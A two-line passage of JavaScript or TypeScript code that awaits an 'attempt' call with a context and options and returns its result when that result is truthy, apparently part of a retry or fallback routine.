     const r = await attempt(ctx, opts);
     if (r) return r;
